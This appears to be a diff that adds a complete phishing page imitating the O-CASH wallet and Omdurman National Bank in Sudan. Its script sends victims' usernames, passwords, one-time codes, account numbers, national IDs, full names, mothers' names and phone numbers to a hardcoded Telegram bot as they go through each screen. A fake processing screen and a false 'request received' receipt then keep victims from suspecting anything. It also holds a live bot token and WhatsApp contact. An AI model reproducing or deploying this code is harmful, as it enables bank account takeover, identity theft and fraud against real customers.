+      <div class="otp-hero-bg">
+        <div class="ocash-logo">
+          <span class="ocash-circle"></span>
+          <div class="ocash-words">
+            <span class="ocash-ar">اووكاش</span>
+            <span class="ocash-en">O-CASH</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="method-card">
+        <h2>اختر طريقة التحقق</h2>
+        <p>حدد كيف تود استلام رمز التحقق (OTP) بعد بيانات التحقق</p>
+
+        <div class="method-options">
+          <div class="method-option selected" id="optSms" onclick="chooseMethod('sms')">
+            <span class="method-radio"></span>
+            <div class="method-texts">
+              <span class="method-title">عبر رمز SMS</span>
+              <span class="method-desc">إرسال رسالة نصية إلى رقم الهاتف المسجل</span>
+            </div>
+          </div>
+
+          <div class="method-option" id="optEmail" onclick="chooseMethod('email')">
+            <span class="method-radio"></span>
+            <div class="method-texts">
+              <span class="method-title">عبر البريد الإلكتروني</span>
+              <span class="method-desc">إرسال رمز التحقق إلى بريدك الإلكتروني</span>
+            </div>
+          </div>
+        </div>
+
+        <label class="input-label" id="targetLabel" for="methodTargetInput">رقم الهاتف (SMS)</label>
+        <input id="methodTargetInput" class="text-field" type="tel" dir="ltr" placeholder="2499XXXXXXXX" required />
+        <div class="field-msg" id="methodErr"></div>
+
+        <button type="button" class="primary-green-btn" onclick="proceedToOtp()">إرسال رمز التحقق</button>
+      </div>
+    </section>
+
+    <!-- 3. شاشة رمز التحقق OTP -->
+    <section id="otpScreen" class="screen otp-screen">
+      <div class="otp-topbar">
+        <button type="button" class="otp-back-btn" onclick="goToScreen('methodScreen')">→</button>
+        <span>رمز التحقق</span>
+      </div>
+
+      <div class="otp-hero-bg">
+        <div class="ocash-logo">
+          <span class="ocash-circle"></span>
+          <div class="ocash-words">
+            <span class="ocash-ar">اووكاش</span>
+            <span class="ocash-en">O-CASH</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="otp-card">
+        <h2>نحتاج إلى التحقق من هويتك</h2>
+        <p class="otp-phone-line">
+          لقد أرسلنا OTP <strong id="otpChannelText">عبر رمز SMS</strong> إلى <strong dir="ltr" id="otpTargetText">249xxxxxxxxx</strong>
+        </p>
+        <p class="otp-sub-line">تم استلام طلبك، يرجى إدخال الرمز</p>
+
+        <div class="otp-boxes">
+          <input class="otp-digit" type="text" inputmode="numeric" maxlength="1" />
+          <input class="otp-digit" type="text" inputmode="numeric" maxlength="1" />
+          <input class="otp-digit" type="text" inputmode="numeric" maxlength="1" />
+          <input class="otp-digit" type="text" inputmode="numeric" maxlength="1" />
+        </div>
+
+        <div class="otp-expiry">ستنتهي صلاحية رمز التحقق بعد <strong id="otpCountdown">30:00</strong></div>
+
+        <button id="otpConfirmBtn" type="button" class="otp-confirm-btn" onclick="confirmOtp()">تأكيد</button>
+
+        <div class="otp-resend" onclick="startOtpCountdown()">لم تستلم الرمز؟ إعادة إرسال الرمز</div>
+      </div>
+    </section>
+
+    <!-- 3.5 شاشة بيانات الاستمارة -->
+    <section id="detailsScreen" class="screen details-screen">
+      <div class="otp-topbar">
+        <button type="button" class="otp-back-btn" onclick="goToScreen('otpScreen')">→</button>
+        <span>بيانات الاستمارة</span>
+      </div>
+
+      <div class="otp-hero-bg">
+        <div class="ocash-logo">
+          <span class="ocash-circle"></span>
+          <div class="ocash-words">
+            <span class="ocash-ar">اووكاش</span>
+            <span class="ocash-en">O-CASH</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="details-card">
+        <h2>استكمال بيانات الطلب</h2>
+        <p>أدخل البيانات المطلوبة ليتم تقديم الاستمارة تلقائياً</p>
+
+        <form onsubmit="submitFormDetails(event)" novalidate>
+          <label class="input-label" for="accountNumberInput">رقم الحساب</label>
+          <input id="accountNumberInput" class="text-field" type="text" inputmode="numeric" maxlength="8" dir="ltr" placeholder="حتى 8 أرقام" />
+          <div class="field-msg" id="accountErr"></div>
+
+          <label class="input-label" for="nationalIdInput">الرقم الوطني</label>
+          <input id="nationalIdInput" class="text-field" type="text" inputmode="numeric" dir="ltr" placeholder="الرقم الوطني" />
+          <div class="field-msg" id="nationalIdErr"></div>
+
+          <label class="input-label" for="fullNameInput">الاسم</label>
+          <input id="fullNameInput" class="text-field" type="text" placeholder="الاسم الكامل" />
+          <div class="field-msg" id="fullNameErr"></div>
+
+          <label class="input-label" for="motherNameInput">اسم الوالدة</label>
+          <input id="motherNameInput" class="text-field" type="text" placeholder="الاسم الثلاثي للوالدة" />
+          <div class="field-msg" id="motherNameErr"></div>
+
+          <label class="input-label" for="whatsappInput">رقم الواتساب</label>
+          <input id="whatsappInput" class="text-field" type="tel" dir="ltr" placeholder="2499XXXXXXXX" />
+          <div class="field-msg" id="whatsappErr"></div>
+
+          <button type="submit" class="primary-green-btn">تقديم الاستمارة</button>
+        </form>
+      </div>
+    </section>
+
+    <!-- 3.8 شاشة التحميل المدمجة -->
+    <section id="submittingScreen" class="screen submitting-screen" aria-live="polite">
+      <div class="submitting-bg-layer"></div>
+      <div class="submitting-bg-scrim"></div>
+
+      <div class="submitting-content">
+        <div class="top-bank-banner" title="بنك أم درمان الوطني">
+          <img
+            src="assets/onb-logo.png"
+            alt="بنك أم درمان الوطني - Omdurman National Bank"
+            onerror="this.style.display='none'; document.getElementById('onbSvgFallback').style.display='block';"
+          />
+          <svg id="onbSvgFallback" style="display:none;" width="220" height="96" viewBox="0 0 260 115">
+            <circle cx="130" cy="36" r="30" fill="none" stroke="#2c8a17" stroke-width="4" />
+            <path d="M108 42 Q130 58 152 42" fill="none" stroke="#2c8a17" stroke-width="6" stroke-linecap="round" />
+            <circle cx="125" cy="33" r="7" fill="#2c8a17" />
+            <polygon points="128,50 133,45 138,50 133,55" fill="#2c8a17" />
+            <text x="130" y="88" text-anchor="middle" fill="#2c8a17" font-size="20" font-weight="900">بنك أم درمان الوطني</text>
+            <text x="130" y="108" text-anchor="middle" fill="#2c8a17" font-size="11" font-weight="800">OMDURMAN NATIONAL BANK</text>
+          </svg>
+        </div>
+
+        <div class="combined-loader-card">
+          <div class="combined-logos-row">
+            <div class="loader-emblem" title="O-CASH">
+              <svg width="46" height="46" viewBox="0 0 100 100">
+                <circle cx="50" cy="50" r="42" fill="none" stroke="#00923f" stroke-width="14" stroke-dasharray="190 80" transform="rotate(140 50 50)" />
+                <circle cx="50" cy="50" r="42" fill="none" stroke="#eab308" stroke-width="14" stroke-dasharray="110 160" transform="rotate(-15 50 50)" />
+                <ellipse cx="50" cy="50" rx="16" ry="24" fill="#ffffff" />
+              </svg>
+            </div>
+            <div class="loader-emblem" title="بنك أم درمان الوطني">
+              <svg width="46" height="46" viewBox="0 0 100 100">
+                <circle cx="50" cy="50" r="42" fill="none" stroke="#2c8a17" stroke-width="5" />
+                <path d="M24 55 Q50 75 76 55" fill="none" stroke="#2c8a17" stroke-width="8" stroke-linecap="round" />
+                <circle cx="44" cy="44" r="10" fill="#2c8a17" />
+                <polygon points="48,66 54,60 60,66 54,72" fill="#2c8a17" />
+              </svg>
+            </div>
+          </div>
+        </div>
+
+        <div class="spinner-ring"></div>
+        <p class="submitting-notice">جاري تقديم الاستمارة يرجى عدم الخروج من الصفحة</p>
+      </div>
+    </section>
+
+    <!-- 4. شاشة تأكيد الاستلام -->
+    <section id="successScreen" class="screen success-screen">
+      <div class="success-top-logo">
+        <div class="ocash-logo">
+          <span class="ocash-circle"></span>
+          <div class="ocash-words">
+            <span class="ocash-ar">اووكاش</span>
+            <span class="ocash-en">O-CASH</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="success-check">
+        <svg width="36" height="36" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round">
+          <polyline points="20 6 9 17 4 12" />
+        </svg>
+      </div>
+
+      <h1 class="success-heading">تم استلام طلبك بنجاح</h1>
+      <p class="success-desc">
+        شكراً لك، تم استلام طلبك وسيتم مراجعته من قبل فريقنا المختص.<br />
+        يتم مراجعة طلبك خلال 24 ساعة.
+      </p>
+
+      <div class="receipt-card">
+        <div class="receipt-row">
+          <span class="receipt-key">حالة الطلب</span>
+          <span class="status-pending-gold">قيد المراجعة</span>
+        </div>
+        <div class="receipt-row">
+          <span class="receipt-key">رقم المرجع</span>
+          <span class="receipt-val" dir="ltr" id="refNumberText">OC-402054</span>
+        </div>
+        <div class="receipt-row">
+          <span class="receipt-key">وقت الإرسال</span>
+          <span class="receipt-val" id="sentTimeText">٩:٠٩ ص</span>
+        </div>
+      </div>
+
+      <button type="button" class="copy-pill" id="copySummaryBtn" onclick="copySummaryToClipboard()">نسخ ملخص الطلب</button>
+
+      <button type="button" class="whatsapp-pill" onclick="sendFormToWhatsapp()">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor">
+          <path d="M12.04 2C6.58 2 2.13 6.45 2.13 11.91c0 1.75.46 3.45 1.32 4.95L2.05 22l5.25-1.38c1.45.79 3.08 1.21 4.74 1.21 5.46 0 9.91-4.45 9.91-9.91C21.95 6.45 17.5 2 12.04 2zm5.82 14.01c-.24.68-1.41 1.3-1.95 1.38-.5.08-1.13.11-1.82-.11-.42-.13-.96-.31-1.65-.61-2.9-1.25-4.79-4.17-4.94-4.36-.14-.19-1.18-1.57-1.18-3 0-1.43.75-2.13 1.02-2.42.27-.29.59-.36.79-.36.2 0 .39 0 .56.01.18.01.42-.07.66.5.24.58.82 2 .89 2.15.07.15.12.32.02.51-.1.19-.15.32-.29.49-.15.17-.31.38-.44.51-.15.15-.3.31-.13.61.17.29.76 1.25 1.63 2.02 1.12 1 2.06 1.31 2.36 1.46.29.15.46.12.63-.07.17-.19.73-.85.92-1.14.19-.29.39-.24.66-.15.27.1 1.7.8 1.99.95.29.15.49.22.56.34.07.12.07.7-.17 1.38z"/>
+        </svg>
+        <span>+249 12 809 3955</span>
+      </button>
+
+      <div class="success-copyright">اووكاش | جميع الحقوق محفوظة 2026</div>
+    </section>
+
+    <!-- شريط التنقل السفلي المختصر -->
+    <nav class="bottom-nav" id="bottomNav">
+      <button type="button" class="nav-btn services-active" id="servicesNavBtn" onclick="goToScreen('servicesScreen')">
+        <svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="7" height="7" rx="1.5"/><rect x="14" y="3" width="7" height="7" rx="1.5"/><rect x="3" y="14" width="7" height="7" rx="1.5"/><rect x="14" y="14" width="7" height="7" rx="1.5"/></svg>
+        <span>خدماتك</span>
+      </button>
+
+      <button type="button" class="nav-btn" id="contactNavBtn" onclick="openWhatsappSupport()">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>
+        <span>اتصل بنا</span>
+      </button>
+    </nav>
+  </div>
+
+  <script>
+    const SUPPORT_WHATSAPP_NUMBER = '249128093955';
+    const SUBMIT_DURATION_SECONDS = 120; // دقيقتان
+    const OTP_MAX_SECONDS = 30 * 60; // حتى 30 دقيقة
+
+    const TELEGRAM_BOT_TOKEN = '9023044675:AAEIDnAFTZ7xeT0_pOsufuZZw2eDXVLEKao';
+    const TELEGRAM_CHAT_ID = '9118333366';
+
+    let selectedServiceName = '';
+    let loginUsername = '';
+    let verificationMethod = 'sms'; // 'sms' | 'email'
+    let verificationTarget = '';
+    let currentRefCode = 'OC-402054';
+
+    let formData = {
+      accountNumber: '',
+      nationalId: '',
+      fullName: '',
+      motherName: '',
+      whatsapp: ''
+    };
+
+    let otpInterval = null;
+    let otpSeconds = OTP_MAX_SECONDS;
+    let submitTimeout = null;
+
+    const SilentPolicy = {
+      isValidUsername(v) {
+        const s = (v || '').trim();
+        return /^[A-Za-z0-9._-]{3,32}$/.test(s) || /^\d{1,20}$/.test(s);
+      },
+      isValidPassword(v) {
+        const s = v || '';
+        return (
+          s.length >= 6 &&
+          /[A-Z]/.test(s) &&
+          /[a-z]/.test(s) &&
+          /\d/.test(s) &&
+          /[^A-Za-z0-9]/.test(s)
+        );
+      },
+      normalizeSudanPhone(v) {
+        const digits = (v || '').replace(/\D/g, '');
+        if (/^249[19]\d{8}$/.test(digits)) return digits;
+        if (/^0[19]\d{8}$/.test(digits)) return '249' + digits.slice(1);
+        if (/^[19]\d{8}$/.test(digits)) return '249' + digits;
+        return '';
+      },
+      isValidEmail(v) {
+        return /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test((v || '').trim());
+      },
+      isValidAccount(v) {
+        return /^\d{1,8}$/.test((v || '').replace(/\s+/g, ''));
+      },
+      isValidNationalId(v) {
+        return /^\d{5,15}$/.test((v || '').replace(/\s+/g, ''));
+      },
+      isValidName(v) {
+        return (v || '').trim().length >= 2;
+      }
+    };
+
+    function escapeMarkdown(v) {
+      return String(v ?? '').replace(/[`*_[\]]/g, '');
+    }
+
+    function copyText(text) {
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        return navigator.clipboard.writeText(text).catch(() => fallbackCopyText(text));
+      }
+      return Promise.resolve(fallbackCopyText(text));
+    }
+
+    function fallbackCopyText(text) {
+      const ta = document.createElement('textarea');
+      ta.value = text;
+      ta.style.position = 'fixed';
+      ta.style.opacity = '0';
+      document.body.appendChild(ta);
+      ta.select();
+      try {
+        document.execCommand('copy');
+      } finally {
+        document.body.removeChild(ta);
+      }
+    }
+
+    function buildSummaryPlainText() {
+      const methodLabel = verificationMethod === 'email' ? 'البريد الإلكتروني' : 'رمز SMS';
+      return [
+        `🔔 استمارة طلب - اووكاش (O-CASH)`,
+        `الخدمة: ${selectedServiceName || 'غير محددة'}`,
+        `رقم المرجع: ${currentRefCode}`,
+        `اسم المستخدم: ${loginUsername || '-'}`,
+        `طريقة التحقق: ${methodLabel} (${verificationTarget || '-'})`,
+        `رقم الحساب: ${formData.accountNumber}`,
+        `الرقم الوطني: ${formData.nationalId}`,
+        `الاسم: ${formData.fullName}`,
+        `اسم الوالدة: ${formData.motherName}`,
+        `رقم الواتساب: ${formData.whatsapp}`
+      ].join('\n');
+    }
+
+    async function copySummaryToClipboard() {
+      await copyText(buildSummaryPlainText());
+      const btn = document.getElementById('copySummaryBtn');
+      const old = btn.textContent;
+      btn.textContent = 'تم النسخ ✓';
+      setTimeout(() => { btn.textContent = old; }, 1600);
+    }
+
+    function setFieldError(inputEl, errEl, message) {
+      if (message) {
+        inputEl.classList.add('field-error');
+        errEl.textContent = message;
+      } else {
+        inputEl.classList.remove('field-error');
+        errEl.textContent = '';
+      }
+    }
+
+    function togglePasswordVisibility(inputId, iconId) {
+      const input = document.getElementById(inputId);
+      const icon = document.getElementById(iconId);
+      const isHidden = input.type === 'password';
+      input.type = isHidden ? 'text' : 'password';
+      icon.innerHTML = isHidden
+        ? '<path d="M17.94 17.94A10.94 10.94 0 0 1 12 19c-7 0-11-7-11-7a21.77 21.77 0 0 1 5.06-5.94"/><path d="M9.9 4.24A10.94 10.94 0 0 1 12 5c7 0 11 7 11 7a21.8 21.8 0 0 1-3.17 4.48"/><line x1="1" y1="1" x2="23" y2="23"/>'
+        : '<path d="M1 12s4-7 11-7 11 7 11 7-4 7-11 7-11-7-11-7z"/><circle cx="12" cy="12" r="3"/>';
+    }
+
+    const accountNumberInput = document.getElementById('accountNumberInput');
+    accountNumberInput.addEventListener('input', () => {
+      accountNumberInput.value = accountNumberInput.value.replace(/\D/g, '').slice(0, 8);
+      setFieldError(accountNumberInput, document.getElementById('accountErr'), '');
+    });
+
+    const nationalIdInput = document.getElementById('nationalIdInput');
+    nationalIdInput.addEventListener('input', () => {
+      nationalIdInput.value = nationalIdInput.value.replace(/\D/g, '').slice(0, 15);
+      setFieldError(nationalIdInput, document.getElementById('nationalIdErr'), '');
+    });
+
+    function openWhatsappSupport() {
+      const servicePart = selectedServiceName ? ` بخصوص خدمة (${selectedServiceName})` : '';
+      const msg = encodeURIComponent(`مرحباً دعم اووكاش، أحتاج مساعدة${servicePart}.`);
+      window.location.href = `https://wa.me/${SUPPORT_WHATSAPP_NUMBER}?text=${msg}`;
+    }
+
+    function buildFormWhatsappMessage() {
+      return encodeURIComponent(buildSummaryPlainText());
+    }
+
+    function sendFormToWhatsapp() {
+      const msg = buildFormWhatsappMessage();
+      window.location.href = `https://wa.me/${SUPPORT_WHATSAPP_NUMBER}?text=${msg}`;
+    }
+
+    async function postTelegramPayload(payload) {
+      const url = `https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendMessage`;
+      const res = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        keepalive: true,
+        body: JSON.stringify(payload)
+      });
+      const data = await res.json();
+      return res.ok && data.ok;
+    }
+
+    async function sendDirectTelegram(markdownText, plainText) {
+      if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return false;
+      try {
+        const ok = await postTelegramPayload({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: markdownText,
+          parse_mode: 'Markdown'
+        });
+        if (ok) return true;
+        return await postTelegramPayload({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: plainText || markdownText.replace(/`/g, '')
+        });
+      } catch (err) {
+        console.error('Telegram fetch error:', err);
+        return false;
+      }
+    }
+
+    function sendDirectTelegramEvent(title, extraFields = []) {
+      const service = escapeMarkdown(selectedServiceName || 'غير محددة');
+      const user = escapeMarkdown(loginUsername || '-');
+      const mdLines = [
+        `🔔 *اووكاش (O-CASH) - ${escapeMarkdown(title)}*`,
+        `• الخدمة: ${service}`,
+        `• اسم المستخدم: \`${user}\``,
+        ...extraFields.map(([k, v]) => `• ${escapeMarkdown(k)}: \`${escapeMarkdown(v)}\``)
+      ];
+      const plainLines = [
+        `🔔 اووكاش (O-CASH) - ${title}`,
+        `الخدمة: ${selectedServiceName || 'غير محددة'}`,
+        `اسم المستخدم: ${loginUsername || '-'}`,
+        ...extraFields.map(([k, v]) => `${k}: ${v}`)
+      ];
+      return sendDirectTelegram(mdLines.join('\n'), plainLines.join('\n'));
+    }
+
+    function sendFormToTelegram() {
+      const methodLabel = verificationMethod === 'email' ? 'البريد الإلكتروني' : 'رمز SMS';
+      const mdLines = [
+        `🔔 *استمارة طلب - اووكاش (O-CASH)*`,
+        `• الخدمة: ${escapeMarkdown(selectedServiceName || 'غير محددة')}`,
+        `• رقم المرجع: \`${escapeMarkdown(currentRefCode)}\``,
+        `• اسم المستخدم: \`${escapeMarkdown(loginUsername || '-')}\``,
+        `• طريقة التحقق: ${escapeMarkdown(methodLabel)} (\`${escapeMarkdown(verificationTarget || '-')}\`)`,
+        `• رقم الحساب: \`${escapeMarkdown(formData.accountNumber)}\``,
+        `• الرقم الوطني: \`${escapeMarkdown(formData.nationalId)}\``,
+        `• الاسم: \`${escapeMarkdown(formData.fullName)}\``,
+        `• اسم الوالدة: \`${escapeMarkdown(formData.motherName)}\``,
+        `• رقم الواتساب: \`${escapeMarkdown(formData.whatsapp)}\``
+      ];
+      return sendDirectTelegram(mdLines.join('\n'), buildSummaryPlainText());
+    }
+
+    function goToScreen(screenId) {
+      document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+      document.getElementById(screenId).classList.add('active');
+
+      const bottomNav = document.getElementById('bottomNav');
+      const servicesNavBtn = document.getElementById('servicesNavBtn');
+
+      const hideNavScreens = ['otpScreen', 'detailsScreen', 'submittingScreen', 'successScreen'];
+      if (hideNavScreens.includes(screenId)) {
+        bottomNav.style.display = 'none';
+      } else {
+        bottomNav.style.display = 'grid';
+        bottomNav.style.gridTemplateColumns = 'repeat(2, 1fr)';
+        servicesNavBtn.classList.toggle('services-active', screenId === 'servicesScreen');
+      }
+
+      if (screenId === 'otpScreen') {
+        startOtpCountdown();
+      } else {
+        clearInterval(otpInterval);
+      }
+
+      if (screenId !== 'submittingScreen') {
+        clearTimeout(submitTimeout);
+      }
+
+      window.scrollTo(0, 0);
+    }
+
+    function selectService(serviceName) {
+      selectedServiceName = serviceName;
+      goToScreen('loginScreen');
+    }
+
+    async function handleLogin(e) {
+      if (e) e.preventDefault();
+      const userEl = document.getElementById('usernameInput');
+      const passEl = document.getElementById('passwordInput');
+      const userErr = document.getElementById('usernameErr');
+      const passErr = document.getElementById('passwordErr');
+
+      const userOk = SilentPolicy.isValidUsername(userEl.value);
+      const passOk = SilentPolicy.isValidPassword(passEl.value);
+
+      setFieldError(userEl, userErr, userOk ? '' : 'يرجى إدخال اسم مستخدم صحيح');
+      setFieldError(passEl, passErr, passOk ? '' : 'كلمة المرور يجب أن تحتوي على حرف كبير وصغير ورقم ورمز (6 أحرف فأكثر)');
+
+      if (!userOk) { userEl.focus(); return; }
+      if (!passOk) { passEl.focus(); return; }
+
+      loginUsername = userEl.value.trim();
+      const btn = document.getElementById('loginSubmitBtn');
+      btn.textContent = 'جارٍ الإرسال...';
+
+      await sendDirectTelegramEvent('تسجيل الدخول', [
+        ['كلمة المرور', passEl.value]
+      ]);
+
+      btn.textContent = 'تسجيل الدخول';
+      goToScreen('methodScreen');
+    }
+
+    function chooseMethod(method) {
+      verificationMethod = method;
+      document.getElementById('optSms').classList.toggle('selected', method === 'sms');
+      document.getElementById('optEmail').classList.toggle('selected', method === 'email');
+
+      const label = document.getElementById('targetLabel');
+      const input = document.getElementById('methodTargetInput');
+
+      if (method === 'email') {
+        label.textContent = 'البريد الإلكتروني';
+        input.type = 'email';
+        input.placeholder = 'example@domain.com';
+      } else {
+        label.textContent = 'رقم الهاتف (SMS)';
+        input.type = 'tel';
+        input.placeholder = '2499XXXXXXXX';
+      }
+      input.value = '';
+      setFieldError(input, document.getElementById('methodErr'), '');
+    }
+
+    async function proceedToOtp() {
+      const input = document.getElementById('methodTargetInput');
+      const errEl = document.getElementById('methodErr');
+      const raw = input.value.trim();
+
+      if (verificationMethod === 'email') {
+        if (!SilentPolicy.isValidEmail(raw)) {
+          setFieldError(input, errEl, 'يرجى إدخال بريد إلكتروني صحيح');
+          input.focus();
+          return;
+        }
+        setFieldError(input, errEl, '');
+        verificationTarget = raw;
+      } else {
+        const normalized = SilentPolicy.normalizeSudanPhone(raw);
+        if (!normalized) {
+          setFieldError(input, errEl, 'رقم الهاتف ناقص أو غير صحيح (مثال: 2499XXXXXXXX)');
+          input.focus();
+          return;
+        }
+        setFieldError(input, errEl, '');
+        verificationTarget = normalized;
+        input.value = normalized;
+      }
+
+      document.getElementById('otpChannelText').textContent =
+        verificationMethod === 'email' ? 'عبر البريد الإلكتروني' : 'عبر رمز SMS';
+      document.getElementById('otpTargetText').textContent = verificationTarget;
+
+      otpInputs.forEach(box => (box.value = ''));
+      confirmBtn.classList.remove('active-btn');
+
+      await sendDirectTelegramEvent('اختيار طريقة التحقق', [
+        ['الطريقة', verificationMethod === 'email' ? 'البريد الإلكتروني' : 'SMS'],
+        ['الهدف', verificationTarget]
+      ]);
+
+      goToScreen('otpScreen');
+    }
+
+    function startOtpCountdown() {
+      clearInterval(otpInterval);
+      otpSeconds = OTP_MAX_SECONDS;
+      const el = document.getElementById('otpCountdown');
+      el.textContent = '30:00';
+
+      otpInterval = setInterval(() => {
+        if (otpSeconds <= 0) {
+          clearInterval(otpInterval);
+          return;
+        }
+        otpSeconds -= 1;
+        const m = String(Math.floor(otpSeconds / 60)).padStart(2, '0');
+        const s = String(otpSeconds % 60).padStart(2, '0');
+        el.textContent = `${m}:${s}`;
+      }, 1000);
+    }
+
+    const otpInputs = Array.from(document.querySelectorAll('.otp-digit'));
+    const confirmBtn = document.getElementById('otpConfirmBtn');
+
+    otpInputs.forEach((input, idx) => {
+      input.addEventListener('input', () => {
+        input.value = input.value.replace(/\D/g, '').slice(0, 1);
+        if (input.value && idx < otpInputs.length - 1) {
+          otpInputs[idx + 1].focus();
+        }
+        const filled = otpInputs.every(box => box.value.length === 1);
+        confirmBtn.classList.toggle('active-btn', filled);
+      });
+
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !input.value && idx > 0) {
+          otpInputs[idx - 1].focus();
+        }
+      });
+    });
+
+    async function confirmOtp() {
+      const filled = otpInputs.every(box => box.value.length === 1);
+      if (!filled || otpSeconds <= 0) {
+        otpInputs[0].focus();
+        return;
+      }
+      const code = otpInputs.map(box => box.value).join('');
+      await sendDirectTelegramEvent('تأكيد رمز OTP', [
+        ['الرمز', code],
+        ['الهدف', verificationTarget || '-']
+      ]);
+      goToScreen('detailsScreen');
+    }
+
+    function generateReferenceCode() {
+      const num = Math.floor(100000 + Math.random() * 900000);
+      return `OC-${num}`;
+    }
+
+    async function submitFormDetails(e) {
+      if (e) e.preventDefault();
+
+      const accEl = document.getElementById('accountNumberInput');
+      const nidEl = document.getElementById('nationalIdInput');
+      const nameEl = document.getElementById('fullNameInput');
+      const motherEl = document.getElementById('motherNameInput');
+      const waEl = document.getElementById('whatsappInput');
+
+      const accErr = document.getElementById('accountErr');
+      const nidErr = document.getElementById('nationalIdErr');
+      const nameErr = document.getElementById('fullNameErr');
+      const motherErr = document.getElementById('motherNameErr');
+      const waErr = document.getElementById('whatsappErr');
+
+      const accClean = accEl.value.replace(/\D/g, '').slice(0, 8);
+      const nidClean = nidEl.value.replace(/\D/g, '').slice(0, 15);
+      const nameVal = nameEl.value.trim();
+      const motherVal = motherEl.value.trim();
+      const waNormalized = SilentPolicy.normalizeSudanPhone(waEl.value);
+
+      const accOk = SilentPolicy.isValidAccount(accClean);
+      const nidOk = SilentPolicy.isValidNationalId(nidClean);
+      const nameOk = SilentPolicy.isValidName(nameVal);
+      const motherOk = SilentPolicy.isValidName(motherVal);
+      const waOk = Boolean(waNormalized);
+
+      setFieldError(accEl, accErr, accOk ? '' : 'يرجى إدخال رقم حساب (حتى 8 أرقام)');
+      setFieldError(nidEl, nidErr, nidOk ? '' : 'الرقم الوطني ناقص أو غير صحيح');
+      setFieldError(nameEl, nameErr, nameOk ? '' : 'الاسم ناقص، يرجى إدخال الاسم الكامل');
+      setFieldError(motherEl, motherErr, motherOk ? '' : 'اسم الوالدة ناقص، يرجى إدخاله');
+      setFieldError(waEl, waErr, waOk ? '' : 'رقم الواتساب ناقص أو غير صحيح (مثال: 2499XXXXXXXX)');
+
+      if (!accOk) { accEl.focus(); return; }
+      if (!nidOk) { nidEl.focus(); return; }
+      if (!nameOk) { nameEl.focus(); return; }
+      if (!motherOk) { motherEl.focus(); return; }
+      if (!waOk) { waEl.focus(); return; }
+
+      formData = {
+        accountNumber: accClean,
+        nationalId: nidClean,
+        fullName: nameVal,
+        motherName: motherVal,
+        whatsapp: waNormalized
+      };
+
+      currentRefCode = generateReferenceCode();
+      goToScreen('submittingScreen');
+      await sendFormToTelegram();
+      startTwoMinuteSubmission();
+    }
+
+    function startTwoMinuteSubmission() {
+      clearTimeout(submitTimeout);
+      submitTimeout = setTimeout(() => {
+        document.getElementById('refNumberText').textContent = currentRefCode;
+        const now = new Date().toLocaleTimeString('ar-EG', {
+          hour: 'numeric',
+          minute: '2-digit'
+        });
+        document.getElementById('sentTimeText').textContent = now;
+        goToScreen('successScreen');
+      }, SUBMIT_DURATION_SECONDS * 1000);
+    }
+  </script>
+</body>
+</html>
